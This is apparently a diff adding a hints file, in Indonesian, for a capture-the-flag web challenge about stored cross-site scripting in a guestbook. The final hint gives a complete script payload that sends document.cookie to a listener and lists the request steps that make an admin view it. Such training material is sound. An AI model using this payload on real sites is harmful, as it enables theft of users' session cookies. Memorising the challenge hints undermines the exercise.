@@ -1,0 +1,17 @@
+challenge_id: 09-web-xss-guestbook
+hints:
+- level: 1
+  title: Cari titik render
+  body: Buku tamu menampilkan konten tanpa escaping di /admin. Uji dengan payload HTML sederhana seperti
+    <b>uji</b> lalu buka /admin lewat laporan.
+  cost: 20
+- level: 2
+  title: Arahkan cookie
+  body: Flag ada di cookie admin_flag yang tidak HttpOnly. Buat <script> yang membuat Image dan mengirim
+    document.cookie ke listener 127.0.0.1 milikmu.
+  cost: 30
+- level: 3
+  title: Urutan eksekusi
+  body: Jalankan listener di 127.0.0.1:9000, POST payload <script>new Image().src='http://127.0.0.1:9000/?c='+encodeURIComponent(document.cookie)</script>
+    ke /api/guestbook, lalu POST /api/report. Tunggu dan periksa log.
+  cost: 40
